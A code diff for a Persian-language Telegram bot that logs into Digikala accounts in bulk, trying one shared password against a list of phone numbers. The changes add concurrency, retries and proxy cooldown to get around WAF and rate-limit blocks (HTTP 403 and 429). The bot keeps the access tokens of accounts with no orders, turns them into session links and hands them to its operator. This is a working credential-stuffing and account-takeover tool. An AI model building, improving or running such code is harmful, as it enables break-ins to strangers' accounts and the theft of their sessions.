@@ -1,5 +1,5 @@
 """
-🚀 Nexus Extractor - PRO TELEGRAM BOT & WEB GATEWAY (PASSWORD LOGIN + BULK PHONES + SET PASSWORD)
+🚀 Nexus Extractor - PRO TELEGRAM BOT & WEB GATEWAY (FAST CONCURRENT + AUTO RETRY + PROXY COOLDOWN)
 """
 import base64
 import hashlib
@@ -15,6 +15,7 @@ import threading
 import time
 import urllib.parse
 import uuid
+from concurrent.futures import ThreadPoolExecutor, as_completed
 from datetime import datetime
 
 import redis
@@ -41,6 +42,11 @@ REDIS_URL = os.environ.get(
 )
 DEFAULT_PASSWORD = os.environ.get("DEFAULT_DIGIKALA_PASSWORD", "")
 
+# تنظیمات سرعت و پایداری لاگین دسته‌ای
+BULK_CONCURRENCY = int(os.environ.get("BULK_CONCURRENCY", "5"))
+MAX_LOGIN_RETRIES = int(os.environ.get("MAX_LOGIN_RETRIES", "3"))
+PROXY_COOLDOWN_SEC = 600  # قرنطینه ۱۰ دقیقه‌ای پروکسی‌های 403 یا تایم‌اوت
+
 APP_SECRET_HEADER = "JetApp-Secure-Client"
 JET_API_BASE = "https://api.digikalajet.ir"
 JET_APP_ID = "08f293bd-0e29-4794-897c-a111b19da003"
@@ -61,16 +67,20 @@ except Exception as e:
 bot = telebot.TeleBot(TOKEN)
 logging.basicConfig(format="%(asctime)s - %(message)s", level=logging.INFO)
 
-# حافظه موقت ربات
+# حافظه موقت ربات و مدیریت سلامت پروکسی‌ها
 user_data = {}
 user_proxies = {}
 user_passwords = {}
+bad_proxy_until = {}
+proxy_lock = threading.Lock()
+file_lock = threading.Lock()
 
 BTN_CLEAN = "📦 دریافت حساب‌های بدون سفارش"
 BTN_STATS = "📊 آمار لینک‌های ساخته شده"
 BTN_PROXY = "🌐 تنظیم پروکسی"
 BTN_PASSWORD = "🔐 تنظیم رمز عبور"
 BTN_BULK_PHONES = "📋 لاگین دسته‌ای لیست شماره‌ها"
+BTN_LINKS_ONLY = "🔗 لینک خروجی"
 BTN_ADMIN = "⚙️ پنل مدیریت"
 
 MENU_BUTTONS = {
@@ -79,6 +89,7 @@ MENU_BUTTONS = {
     BTN_PROXY,
     BTN_PASSWORD,
     BTN_BULK_PHONES,
+    BTN_LINKS_ONLY,
     BTN_ADMIN,
 }
 
@@ -104,6 +115,31 @@ def format_proxy(p_str):
     if not re.match(r"^(http|https|socks4|socks5)://", p_str):
         p_str = f"http://{p_str}"
     return p_str
+
+
+def pick_healthy_proxy(proxies, exclude=None):
+    """انتخاب پروکسی سالم خارج از قرنطینه و غیرتکراری در تلاش‌های مجدد"""
+    if not proxies:
+        return None
+    exclude = exclude or set()
+    now = time.monotonic()
+    with proxy_lock:
+        healthy = [
+            p for p in proxies
+            if p not in exclude and bad_proxy_until.get(p, 0.0) <= now
+        ]
+        if not healthy:
+            healthy = [p for p in proxies if bad_proxy_until.get(p, 0.0) <= now]
+        if not healthy:
+            healthy = list(proxies)
+        return random.choice(healthy)
+
+
+def mark_proxy_bad(proxy_url, seconds=PROXY_COOLDOWN_SEC):
+    if not proxy_url:
+        return
+    with proxy_lock:
+        bad_proxy_until[proxy_url] = time.monotonic() + seconds
 
 
 def get_user_password(chat_id):
@@ -143,6 +179,69 @@ def extract_phone_list(raw_text):
                 seen.add(norm)
                 phones.append(norm)
     return phones
+
+
+def extract_pure_links():
+    """استخراج فقط لینک‌های خروجی بدون متن یا اطلاعات اضافه از Redis یا فایل"""
+    links = []
+    seen = set()
+
+    if redis_client:
+        try:
+            records = redis_client.hgetall("jet:bulk_accounts") or {}
+            for _, val in records.items():
+                try:
+                    data = json.loads(val)
+                    tok = (data.get("token") or "").strip()
+                    link = (data.get("link") or "").strip()
+                    if not link and tok:
+                        link = f"{WEBHOOK_URL}/auth/{tok}"
+                    if link and link not in seen:
+                        seen.add(link)
+                        links.append(link)
+                except Exception:
+                    continue
+        except Exception as e:
+            logging.error(f"Redis Pure Links Error: {e}")
+
+    if not links and os.path.exists(CLEAN_ACCOUNTS_FILE):
+        try:
+            with open(CLEAN_ACCOUNTS_FILE, "r", encoding="utf-8") as f:
+                for line in f:
+                    line = line.strip()
+                    if not line:
+                        continue
+                    try:
+                        obj = json.loads(line)
+                        link = (obj.get("link") or "").strip()
+                        if link and link not in seen:
+                            seen.add(link)
+                            links.append(link)
+                    except Exception:
+                        m = re.search(r"https?://\S+", line)
+                        if m and m.group(0) not in seen:
+                            seen.add(m.group(0))
+                            links.append(m.group(0))
+        except Exception:
+            pass
+
+    return links
+
+
+def deliver_pure_links(chat_id, is_admin=True):
+    """ارسال صرفاً آدرس لینک‌ها (بدون توضیح یا متن اضافه)"""
+    links = extract_pure_links()
+    if not links:
+        bot.send_message(chat_id, "—", reply_markup=get_main_keyboard(is_admin))
+        return
+
+    pure_text = "\n".join(links)
+    if len(pure_text) <= 3800:
+        bot.send_message(chat_id, pure_text, reply_markup=get_main_keyboard(is_admin))
+    else:
+        file_bytes = io.BytesIO((pure_text + "\n").encode("utf-8"))
+        file_bytes.name = f"links_{datetime.now().strftime('%Y%m%d_%H%M%S')}.txt"
+        bot.send_document(chat_id, file_bytes)
 
 
 def extract_hidden_inputs(form):
@@ -215,7 +314,7 @@ def follow_oidc_redirects_for_code(session, initial_res, logs):
             if auth_code:
                 break
             next_url = urllib.parse.urljoin(curr_res.url, loc)
-            curr_res = session.get(next_url, allow_redirects=False, timeout=12)
+            curr_res = session.get(next_url, allow_redirects=False, timeout=(10, 18))
             logs.append(f"▶️ Follow Redirect #{hop + 1} | Status: {curr_res.status_code}")
             continue
 
@@ -234,9 +333,9 @@ def follow_oidc_redirects_for_code(session, initial_res, logs):
                 auto_payload = extract_all_form_inputs(auto_form)
                 session.headers.update({"Referer": curr_res.url})
                 if auto_method == "get":
-                    curr_res = session.get(auto_action, params=auto_payload, allow_redirects=False, timeout=12)
+                    curr_res = session.get(auto_action, params=auto_payload, allow_redirects=False, timeout=(10, 18))
                 else:
-                    curr_res = session.post(auto_action, data=auto_payload, allow_redirects=False, timeout=12)
+                    curr_res = session.post(auto_action, data=auto_payload, allow_redirects=False, timeout=(10, 18))
                 logs.append(f"↪️ Auto-Submit Form #{hop + 1} ({auto_method.upper()}) | Status: {curr_res.status_code}")
                 continue
 
@@ -260,13 +359,15 @@ def get_main_keyboard(is_admin=False):
     btn_proxy = types.KeyboardButton(BTN_PROXY)
     btn_pw = types.KeyboardButton(BTN_PASSWORD)
     btn_bulk = types.KeyboardButton(BTN_BULK_PHONES)
+    btn_links = types.KeyboardButton(BTN_LINKS_ONLY)
     markup.add(btn_clean, btn_stats)
     markup.add(btn_pw, btn_bulk)
     if is_admin:
         btn_admin = types.KeyboardButton(BTN_ADMIN)
-        markup.add(btn_proxy, btn_admin)
+        markup.add(btn_links, btn_proxy)
+        markup.add(btn_admin)
     else:
-        markup.add(btn_proxy)
+        markup.add(btn_links, btn_proxy)
     return markup
 
 
@@ -276,6 +377,7 @@ def get_admin_inline_markup():
         types.InlineKeyboardButton("📊 بروزرسانی آمار لینک‌ها", callback_data="adm_stats"),
         types.InlineKeyboardButton("🔐 تنظیم رمز عبور", callback_data="adm_set_password"),
         types.InlineKeyboardButton("📋 لاگین دسته‌ای لیست شماره‌ها", callback_data="adm_bulk_phones"),
+        types.InlineKeyboardButton("🔗 لینک خروجی", callback_data="adm_pure_links"),
         types.InlineKeyboardButton("🔗 دریافت فایل لینک‌های ساخته شده", callback_data="adm_export_links"),
         types.InlineKeyboardButton("📦 دریافت فایل حساب‌های بدون سفارش", callback_data="adm_export_clean"),
         types.InlineKeyboardButton("🌐 تنظیم پروکسی", callback_data="adm_set_proxy"),
@@ -285,6 +387,11 @@ def get_admin_inline_markup():
 
 def get_link_stats(chat_id=None):
     """محاسبه آمار دقیق لینک‌ها و اکانت‌های ذخیره‌شده"""
+    now = time.monotonic()
+    plist = user_proxies.get(chat_id, []) if chat_id else []
+    with proxy_lock:
+        active_proxies = sum(1 for p in plist if bad_proxy_until.get(p, 0.0) <= now)
+
     stats = {
         "redis_ok": False,
         "bulk_links": 0,
@@ -292,7 +399,8 @@ def get_link_stats(chat_id=None):
         "total_created_counter": 0,
         "skipped_ordered_counter": 0,
         "clean_file_count": 0,
-        "proxy_count": len(user_proxies.get(chat_id, [])) if chat_id else 0,
+        "proxy_count": len(plist),
+        "healthy_proxy_count": active_proxies,
         "has_password": bool(get_user_password(chat_id)) if chat_id else bool(DEFAULT_PASSWORD),
     }
 
@@ -332,7 +440,7 @@ def format_stats_message(chat_id=None):
         f"• کل لینک‌های ساخته‌شده (ثبت‌شده): <b>{s['total_created_counter']}</b>\n"
         f"• اکانت‌های خریددارِ رد شده (ذخیره‌نشده): <b>{s['skipped_ordered_counter']}</b>\n"
         f"• تعداد رکورد فایل متنی بدون سفارش: <b>{s['clean_file_count']}</b>\n"
-        f"• پروکسی‌های فعال شما: <b>{s['proxy_count']}</b>\n\n"
+        f"• پروکسی‌های سالم / کل: <b>{s['healthy_proxy_count']} / {s['proxy_count']}</b>\n\n"
         f"🕒 بروزرسانی: <code>{datetime.now().strftime('%Y-%m-%d %H:%M:%S')}</code>"
     )
 
@@ -364,7 +472,7 @@ def finalize_authenticated_session(chat_id, phone, session, verifier, redirect_u
     res_token = session.post(
         "https://auth.digikala.com/realms/dk-group/protocol/openid-connect/token",
         data=token_data,
-        timeout=12,
+        timeout=(10, 18),
     )
     logs.append(f"◀️ Token Exchange | Status: {res_token.status_code}")
 
@@ -455,6 +563,7 @@ def finalize_authenticated_session(chat_id, phone, session, verifier, redirect_u
             record = {
                 "phone": phone,
                 "token": session_token,
+                "link": generated_link,
                 "name": "کاربر دیجی‌کالا",
                 "created_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
                 "data": final_json,
@@ -469,11 +578,12 @@ def finalize_authenticated_session(chat_id, phone, session, verifier, redirect_u
     else:
         order_status_text = "⚠️ اکانت بدون سفارش است (ردیس متصل نیست)."
 
-    try:
-        with open(CLEAN_ACCOUNTS_FILE, "a", encoding="utf-8") as f:
-            f.write(f"{json.dumps({'phone': phone, 'link': generated_link, 'data': final_json}, ensure_ascii=False)}\n")
-    except Exception:
-        pass
+    with file_lock:
+        try:
+            with open(CLEAN_ACCOUNTS_FILE, "a", encoding="utf-8") as f:
+                f.write(f"{json.dumps({'phone': phone, 'link': generated_link, 'data': final_json}, ensure_ascii=False)}\n")
+        except Exception:
+            pass
 
     payload = {
         "phone": phone,
@@ -486,18 +596,18 @@ def finalize_authenticated_session(chat_id, phone, session, verifier, redirect_u
     send_final_file(chat_id, final_message, logs, payload, is_admin=is_admin)
 
 
-def run_single_password_check(phone, password, proxies, logs):
-    """اجرای یک چرخه ورود با رمز عبور و بررسی سابقه خرید برای یک شماره"""
+def _attempt_single_password_check(phone, password, proxy_url, logs):
+    """یک تلاش منفرد روی یک پروکسی مشخص؛ خروجی: (status, info, data, retryable_proxy)"""
     session = requests.Session()
-    if proxies:
-        proxy_url = random.choice(proxies)
+    if proxy_url:
         session.proxies = {"http": proxy_url, "https": proxy_url}
         logs.append(f"[{phone}] 🌐 Proxy: {proxy_url}")
 
     session.headers.update({
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36",
         "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
         "Accept-Language": "fa,en-US;q=0.7,en;q=0.3",
+        "Connection": "keep-alive",
         "Referer": "https://www.digikala.com/",
     })
 
@@ -513,38 +623,57 @@ def run_single_password_check(phone, password, proxies, logs):
         f"&code_challenge={challenge}&code_challenge_method=S256"
     )
 
-    res = session.get(auth_url, timeout=12)
+    try:
+        res = session.get(auth_url, timeout=(10, 18))
+    except requests.RequestException as exc:
+        return "error", f"خطای شبکه در اتصال اولیه ({type(exc).__name__})", None, True
+
+    if res.status_code in (403, 429, 502, 503, 504):
+        return "error", f"بلاک یا خطای سرور احراز هویت (HTTP {res.status_code})", None, True
     if res.status_code != 200:
-        return "error", f"خطای دریافت صفحه احراز هویت (HTTP {res.status_code})", None
+        return "error", f"خطای دریافت صفحه احراز هویت (HTTP {res.status_code})", None, False
 
     soup = BeautifulSoup(res.text, "html.parser")
     form = soup.find("form")
     if not form or not form.get("action"):
-        return "error", "فرم شماره موبایل یافت نشد", None
+        return "error", "فرم شماره موبایل یافت نشد", None, True
 
     action_url = urllib.parse.urljoin(res.url, form.get("action").replace("&amp;", "&"))
     phone_payload = extract_hidden_inputs(form)
     phone_payload.update({"username": phone, "rememberMe": "on"})
     session.headers.update({"Referer": res.url})
-    res = session.post(action_url, data=phone_payload, timeout=12)
+
+    try:
+        res = session.post(action_url, data=phone_payload, timeout=(10, 18))
+    except requests.RequestException as exc:
+        return "error", f"خطای شبکه هنگام ارسال شماره ({type(exc).__name__})", None, True
+
+    if res.status_code in (403, 429, 502, 503, 504):
+        return "error", f"بلاک موقت هنگام ارسال شماره (HTTP {res.status_code})", None, True
 
     soup = BeautifulSoup(res.text, "html.parser")
     form_pw = soup.find("form", {"id": "dk-form-login"}) or soup.find("form")
     pw_input = soup.find("input", {"name": "password"}) or soup.find("input", {"type": "password"})
 
     if not form_pw or not pw_input or not form_pw.get("action"):
-        return "no_password_form", "فرم رمز عبور نمایش داده نشد (احتمالاً نیاز به OTP دارد)", None
+        return "no_password_form", "فرم رمز عبور نمایش داده نشد (احتمالاً نیاز به OTP دارد)", None, False
 
     pw_action = urllib.parse.urljoin(res.url, form_pw.get("action").replace("&amp;", "&"))
     pw_payload = extract_all_form_inputs(form_pw)
     pw_payload[pw_input.get("name") or "password"] = password
     session.headers.update({"Referer": res.url})
-    pw_res = session.post(pw_action, data=pw_payload, allow_redirects=False, timeout=12)
 
-    auth_code, curr_res = follow_oidc_redirects_for_code(session, pw_res, logs)
+    try:
+        pw_res = session.post(pw_action, data=pw_payload, allow_redirects=False, timeout=(10, 18))
+        auth_code, curr_res = follow_oidc_redirects_for_code(session, pw_res, logs)
+    except requests.RequestException as exc:
+        return "error", f"خطای شبکه هنگام تایید رمز ({type(exc).__name__})", None, True
+
     if not auth_code:
+        if curr_res.status_code in (403, 429, 502, 503, 504):
+            return "error", f"بلاک WAF در مرحله رمز (HTTP {curr_res.status_code})", None, True
         err_txt = extract_html_error(curr_res.text) if curr_res.status_code == 200 else f"HTTP {curr_res.status_code}"
-        return "auth_failed", err_txt or "رمز اشتباه یا کد OIDC دریافت نشد", None
+        return "auth_failed", err_txt or "رمز اشتباه یا کد OIDC دریافت نشد", None, False
 
     token_data = {
         "code": auth_code,
@@ -553,19 +682,25 @@ def run_single_password_check(phone, password, proxies, logs):
         "redirect_uri": redirect_uri,
         "code_verifier": verifier,
     }
-    res_token = session.post(
-        "https://auth.digikala.com/realms/dk-group/protocol/openid-connect/token",
-        data=token_data,
-        timeout=12,
-    )
+    try:
+        res_token = session.post(
+            "https://auth.digikala.com/realms/dk-group/protocol/openid-connect/token",
+            data=token_data,
+            timeout=(10, 18),
+        )
+    except requests.RequestException as exc:
+        return "error", f"خطای شبکه در دریافت توکن ({type(exc).__name__})", None, True
+
+    if res_token.status_code in (403, 429, 502, 503, 504):
+        return "error", f"بلاک در دریافت توکن (HTTP {res_token.status_code})", None, True
     if res_token.status_code != 200:
-        return "error", f"خطا در دریافت توکن (HTTP {res_token.status_code})", None
+        return "error", f"خطا در دریافت توکن (HTTP {res_token.status_code})", None, False
 
     tokens = res_token.json()
     access_token = tokens.get("access_token")
     refresh_token = tokens.get("refresh_token")
     if not access_token:
-        return "error", "access_token خالی بود", None
+        return "error", "access_token خالی بود", None, False
 
     session.cookies.set("Digikala:User:Token:v2", access_token, domain=".api.digikala.com", path="/", secure=True)
     if refresh_token:
@@ -573,9 +708,9 @@ def run_single_password_check(phone, password, proxies, logs):
 
     total_orders, jet_token, jet_refresh = check_purchase_history(session, access_token, logs)
     if total_orders is None:
-        return "error", "خطا در استعلام سابقه خرید", None
+        return "error", "خطا در استعلام سابقه خرید (احتمال بلاک IP پروکسی)", None, True
     if total_orders > 0:
-        return "ordered", f"دارای {total_orders} سفارش", None
+        return "ordered", f"دارای {total_orders} سفارش", None, False
 
     extension_cookies = [
         {
@@ -621,6 +756,7 @@ def run_single_password_check(phone, password, proxies, logs):
         record = {
             "phone": phone,
             "token": session_token,
+            "link": generated_link,
             "name": "کاربر دیجی‌کالا",
             "created_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
             "data": final_json,
@@ -629,13 +765,40 @@ def run_single_password_check(phone, password, proxies, logs):
         pipe.incr("jet:stats:created_links")
         pipe.execute()
 
-    try:
-        with open(CLEAN_ACCOUNTS_FILE, "a", encoding="utf-8") as f:
-            f.write(f"{json.dumps({'phone': phone, 'link': generated_link, 'data': final_json}, ensure_ascii=False)}\n")
-    except Exception:
-        pass
+    with file_lock:
+        try:
+            with open(CLEAN_ACCOUNTS_FILE, "a", encoding="utf-8") as f:
+                f.write(f"{json.dumps({'phone': phone, 'link': generated_link, 'data': final_json}, ensure_ascii=False)}\n")
+        except Exception:
+            pass
 
-    return "clean", generated_link, final_json
+    return "clean", generated_link, final_json, False
+
+
+def run_single_password_check(phone, password, proxies, logs):
+    """اجرای لاگین با رمز عبور همراه با قرنطینه پروکسی‌های بد و تلاش مجدد خودکار"""
+    tried_proxies = set()
+    last_status, last_info, last_data = "error", "خطای نامشخص", None
+
+    for attempt in range(1, MAX_LOGIN_RETRIES + 1):
+        proxy_url = pick_healthy_proxy(proxies, exclude=tried_proxies)
+        if proxy_url:
+            tried_proxies.add(proxy_url)
+
+        status, info, data, retryable_proxy = _attempt_single_password_check(
+            phone, password, proxy_url, logs
+        )
+        last_status, last_info, last_data = status, info, data
+
+        if not retryable_proxy:
+            return status, info, data
+
+        mark_proxy_bad(proxy_url)
+        if attempt < MAX_LOGIN_RETRIES:
+            logs.append(f"[{phone}] 🔁 تلاش مجدد ({attempt + 1}/{MAX_LOGIN_RETRIES}) با پروکسی سالم جدید پس از: {info}")
+            time.sleep(0.35)
+
+    return last_status, last_info, last_data
 
 
 def build_jet_headers(jet_token=None):
@@ -688,7 +851,6 @@ def check_purchase_history(session, dk_token, logs):
     """
     استخراج تاریخچه خریدها از طریق API دیجی‌کالاجت.
     خروجی: تاپل (total_orders, jet_token, jet_refresh).
-    اگر بررسی با خطا مواجه شود، total_orders برابر None برمی‌گردد تا اکانت اشتباهاً خام ذخیره نشود.
     """
     try:
         logs.append("▶️ در حال بررسی سوابق خرید (ارتباط با دیجی‌کالاجت)...")
@@ -701,27 +863,38 @@ def check_purchase_history(session, dk_token, logs):
             "User-Agent": session.headers.get("User-Agent", "Mozilla/5.0"),
         }
 
-        res_sa = session.get(
-            "https://api.digikala.com/super-app/v1/sso/jet/",
-            params={"redirect_url": "/?utm_source=digikala-superweb"},
-            headers=sa_headers,
-            allow_redirects=False,
-            timeout=12,
-        )
-        sa_token = extract_sa_token_from_url(res_sa.headers.get("Location"))
+        sa_token = None
+        last_sa_code = "NoResponse"
+        for attempt in range(3):
+            try:
+                res_sa = session.get(
+                    "https://api.digikala.com/super-app/v1/sso/jet/",
+                    params={"redirect_url": "/?utm_source=digikala-superweb"},
+                    headers=sa_headers,
+                    allow_redirects=False,
+                    timeout=(10, 18),
+                )
+                last_sa_code = res_sa.status_code
+                sa_token = extract_sa_token_from_url(res_sa.headers.get("Location"))
+                if not sa_token and res_sa.status_code not in (403, 429):
+                    res_sa_redirect = session.get(
+                        "https://api.digikala.com/super-app/v1/sso/jet/",
+                        params={"redirect_url": "/?utm_source=digikala-superweb"},
+                        headers=sa_headers,
+                        allow_redirects=True,
+                        timeout=(10, 18),
+                    )
+                    last_sa_code = res_sa_redirect.status_code
+                    sa_token = extract_sa_token_from_url(res_sa_redirect.url)
+                if sa_token:
+                    break
+            except requests.RequestException:
+                pass
+            if attempt < 2:
+                time.sleep(0.4)
 
         if not sa_token:
-            res_sa_redirect = session.get(
-                "https://api.digikala.com/super-app/v1/sso/jet/",
-                params={"redirect_url": "/?utm_source=digikala-superweb"},
-                headers=sa_headers,
-                allow_redirects=True,
-                timeout=12,
-            )
-            sa_token = extract_sa_token_from_url(res_sa_redirect.url)
-
-        if not sa_token:
-            logs.append(f"❌ خطا در دریافت SA_TOKEN | Status: {res_sa.status_code}")
+            logs.append(f"❌ خطا در دریافت SA_TOKEN | Status: {last_sa_code}")
             return None, None, None
 
         jet_headers = build_jet_headers()
@@ -732,7 +905,7 @@ def check_purchase_history(session, dk_token, logs):
                     f"{JET_API_BASE}/super-app-sso/",
                     headers=jet_headers,
                     json={"dsa_token": sa_token},
-                    timeout=15,
+                    timeout=(10, 18),
                 )
                 if res_jet.status_code == 200:
                     break
@@ -759,7 +932,7 @@ def check_purchase_history(session, dk_token, logs):
             for _ in range(3):
                 try:
                     hdrs = build_jet_headers(tok)
-                    r_ord = session.get(f"{JET_API_BASE}/order-shipments/?ch=jj", headers=hdrs, timeout=20)
+                    r_ord = session.get(f"{JET_API_BASE}/order-shipments/?ch=jj", headers=hdrs, timeout=(10, 20))
                     last_code = r_ord.status_code
                     try:
                         last_payload = r_ord.json()
@@ -781,7 +954,7 @@ def check_purchase_history(session, dk_token, logs):
                     f"{JET_API_BASE}/user/refresh-token/?ch=jj",
                     headers={"User-Agent": "Mozilla/5.0", "Content-Type": "application/json"},
                     json={"refresh_token": jet_refresh, "token": jet_token},
-                    timeout=20,
+                    timeout=(10, 20),
                 )
                 if r_ref.status_code == 200:
                     ref_json = r_ref.json()
@@ -825,7 +998,7 @@ def send_welcome(message):
     )
     bot.send_message(
         chat_id,
-        "📱 برای استخراج تکی شماره موبایل را بفرستید، یا برای بررسی لیست با رمز از دکمه‌ها استفاده کنید:",
+        "📱 برای استخراج تکی شماره موبایل را بفرستید، یا برای بررسی سریع لیست از دکمه‌ها استفاده کنید:",
         reply_markup=get_main_keyboard(is_admin=True),
     )
 
@@ -853,6 +1026,13 @@ def show_stats_handler(message):
         reply_markup=get_main_keyboard(is_admin=True),
         parse_mode="HTML",
     )
+
+
+@bot.message_handler(func=lambda m: m.text == BTN_LINKS_ONLY)
+def pure_links_button_handler(message):
+    if message.from_user.id not in ADMIN_IDS:
+        return
+    deliver_pure_links(message.chat.id, is_admin=True)
 
 
 @bot.message_handler(func=lambda m: m.text == BTN_PASSWORD or m.text == "/password")
@@ -948,38 +1128,93 @@ def process_bulk_phones_input(message):
         return
 
     proxies = user_proxies.get(chat_id, [])
-    bot.send_message(chat_id, f"⏳ شروع بررسی {len(phones)} شماره با رمز تنظیم‌شده...")
+    workers = min(BULK_CONCURRENCY, len(phones))
+    progress_msg = bot.send_message(
+        chat_id,
+        f"⚡ در حال شروع بررسی موازی <b>{len(phones)}</b> شماره (همزمانی: {workers})...",
+        parse_mode="HTML",
+    )
 
     def _worker():
-        logs = [f"====== [ لاگین دسته‌ای {len(phones)} شماره ] ======"]
+        t_start = time.monotonic()
+        logs = [f"====== [ لاگین دسته‌ای {len(phones)} شماره | همزمانی: {workers} ] ======"]
         clean_links = []
         ordered_cnt = 0
         failed_items = []
+        done_cnt = 0
+        last_edit_ts = 0.0
+        state_lock = threading.Lock()
 
-        for idx, ph in enumerate(phones, 1):
+        def _render_progress(current_phone, current_note, force=False):
+            nonlocal last_edit_ts
+            now = time.monotonic()
+            if not force and (now - last_edit_ts) < 1.5 and done_cnt < len(phones):
+                return
+            pct = int((done_cnt / len(phones)) * 100) if phones else 100
+            bar_len = 10
+            filled = min(bar_len, int((pct / 100) * bar_len))
+            bar = "▓" * filled + "░" * (bar_len - filled)
+            elapsed = time.monotonic() - t_start
+            text = (
+                f"⚡ <b>گزارش لحظه‌ای پیشرفت</b> ({pct}%)\n"
+                f"<code>[{bar}]</code> <b>{done_cnt}/{len(phones)}</b> ({elapsed:.1f}s)\n\n"
+                f"📱 آخرین شماره: <code>{current_phone}</code>\n"
+                f"📌 وضعیت: {html.escape(current_note)}\n\n"
+                f"✅ سالم (بدون سفارش): <b>{len(clean_links)}</b>\n"
+                f"🚫 دارای سابقه خرید: <b>{ordered_cnt}</b>\n"
+                f"❌ ناموفق / نیاز به OTP: <b>{len(failed_items)}</b>"
+            )
             try:
-                status, info, _ = run_single_password_check(ph, password, proxies, logs)
-                if status == "clean":
-                    clean_links.append(f"{ph} | {info}")
-                    logs.append(f"[{idx}/{len(phones)}] ✅ {ph}: بدون سفارش -> {info}")
-                elif status == "ordered":
-                    ordered_cnt += 1
-                    if redis_client:
-                        try:
-                            redis_client.incr("jet:stats:skipped_ordered")
-                        except Exception:
-                            pass
-                    logs.append(f"[{idx}/{len(phones)}] 🚫 {ph}: {info}")
-                else:
-                    failed_items.append(f"{ph}: {info}")
-                    logs.append(f"[{idx}/{len(phones)}] ❌ {ph}: {info}")
-            except Exception as exc:
-                failed_items.append(f"{ph}: {exc}")
-                logs.append(f"[{idx}/{len(phones)}] ❌ {ph}: خطای غیرمنتظره {exc}")
-            time.sleep(0.5)
+                bot.edit_message_text(
+                    chat_id=chat_id,
+                    message_id=progress_msg.message_id,
+                    text=text,
+                    parse_mode="HTML",
+                )
+                last_edit_ts = time.monotonic()
+            except Exception:
+                pass
 
+        def _process_one(idx, ph):
+            local_logs = []
+            try:
+                status, info, _ = run_single_password_check(ph, password, proxies, local_logs)
+                return idx, ph, status, info, local_logs
+            except Exception as exc:
+                return idx, ph, "error", f"خطای غیرمنتظره: {exc}", local_logs
+
+        _render_progress(phones[0], "در حال ارسال درخواست‌های هم‌زمان...", force=True)
+
+        with ThreadPoolExecutor(max_workers=workers) as pool:
+            futures = [pool.submit(_process_one, idx, ph) for idx, ph in enumerate(phones, 1)]
+            for fut in as_completed(futures):
+                idx, ph, status, info, local_logs = fut.result()
+                with state_lock:
+                    done_cnt += 1
+                    logs.extend(local_logs)
+                    if status == "clean":
+                        clean_links.append(f"{ph} | {info}")
+                        note = "✅ بدون سفارش و ذخیره شد"
+                        logs.append(f"[{done_cnt}/{len(phones)}] ✅ {ph}: بدون سفارش -> {info}")
+                    elif status == "ordered":
+                        ordered_cnt += 1
+                        note = f"🚫 {info}"
+                        if redis_client:
+                            try:
+                                redis_client.incr("jet:stats:skipped_ordered")
+                            except Exception:
+                                pass
+                        logs.append(f"[{done_cnt}/{len(phones)}] 🚫 {ph}: {info}")
+                    else:
+                        failed_items.append(f"{ph}: {info}")
+                        note = f"❌ {info[:60]}"
+                        logs.append(f"[{done_cnt}/{len(phones)}] ❌ {ph}: {info}")
+
+                    _render_progress(ph, note, force=(done_cnt == len(phones)))
+
+        elapsed_total = time.monotonic() - t_start
         summary = (
-            f"✅ بررسی {len(phones)} شماره تمام شد:\n"
+            f"✅ بررسی <b>{len(phones)}</b> شماره در <b>{elapsed_total:.1f} ثانیه</b> تمام شد:\n"
             f"• سالم و بدون سفارش: <b>{len(clean_links)}</b>\n"
             f"• دارای سابقه خرید: <b>{ordered_cnt}</b>\n"
             f"• ناموفق / نیاز به OTP: <b>{len(failed_items)}</b>"
@@ -1019,6 +1254,10 @@ def admin_callback(call):
                 reply_markup=get_admin_inline_markup(),
                 parse_mode="HTML",
             )
+        return
+
+    if call.data == "adm_pure_links":
+        deliver_pure_links(chat_id, is_admin=True)
         return
 
     if call.data == "adm_set_password":
@@ -1148,6 +1387,9 @@ def process_proxy_list(message):
 
         if proxies_list:
             user_proxies[chat_id] = proxies_list
+            with proxy_lock:
+                for p in proxies_list:
+                    bad_proxy_until.pop(p, None)
             bot.send_message(
                 chat_id,
                 f"✅ تعداد {len(proxies_list)} پروکسی تنظیم شد.\n\nاکنون شماره موبایل را بفرستید.",
@@ -1174,8 +1416,8 @@ def process_phone_step(message):
         session = requests.Session()
 
         proxies = user_proxies.get(chat_id, [])
-        if proxies:
-            proxy_url = random.choice(proxies)
+        proxy_url = pick_healthy_proxy(proxies)
+        if proxy_url:
             session.proxies = {"http": proxy_url, "https": proxy_url}
             logs.append(f"🌐 Proxy in use: {proxy_url}")
         else:
@@ -1183,7 +1425,7 @@ def process_phone_step(message):
             logs.append("⚠️ توجه: اتصال مستقیم از سرور خارج ممکن است توسط دیجی‌کالا مسدود شود.")
 
         session.headers.update({
-            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36",
             "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
             "Accept-Language": "fa,en-US;q=0.7,en;q=0.3",
         })
@@ -1201,11 +1443,12 @@ def process_phone_step(message):
         )
 
         session.headers.update({"Referer": "https://www.digikala.com/"})
-        res = session.get(auth_url, timeout=12)
+        res = session.get(auth_url, timeout=(10, 18))
         logs.append(f"▶️ GET Auth URL | Status: {res.status_code}")
 
         if res.status_code == 403:
-            send_final_file(chat_id, "❌ آی‌پی سرور توسط دیجی‌کالا مسدود است (403). حتماً پروکسی ایرانی تنظیم کنید.", logs, is_admin=is_admin)
+            mark_proxy_bad(proxy_url)
+            send_final_file(chat_id, "❌ آی‌پی پروکسی فعلی مسدود بود (403) و موقتاً کنار گذاشته شد. دوباره تلاش کنید.", logs, is_admin=is_admin)
             return
 
         soup = BeautifulSoup(res.text, "html.parser")
@@ -1219,7 +1462,7 @@ def process_phone_step(message):
         phone_payload = extract_hidden_inputs(form)
         phone_payload.update({"username": phone, "rememberMe": "on"})
